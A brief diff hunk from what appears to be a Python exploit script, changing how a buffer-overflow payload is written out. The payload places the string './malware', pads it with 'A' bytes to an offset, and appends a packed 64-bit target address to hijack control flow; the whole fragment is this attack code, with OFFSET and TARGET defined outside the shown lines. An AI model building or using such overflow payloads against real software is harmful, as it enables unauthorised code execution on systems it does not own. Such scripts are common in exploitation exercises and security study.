@@ -14,4 +14,4 @@ payload  = b"./malware\x00"
 payload += b"A" * (OFFSET - len(payload))
 payload += struct.pack("<Q", TARGET)
 
-os.write(1, payload)
+sys.stdout.buffer.write(payload)
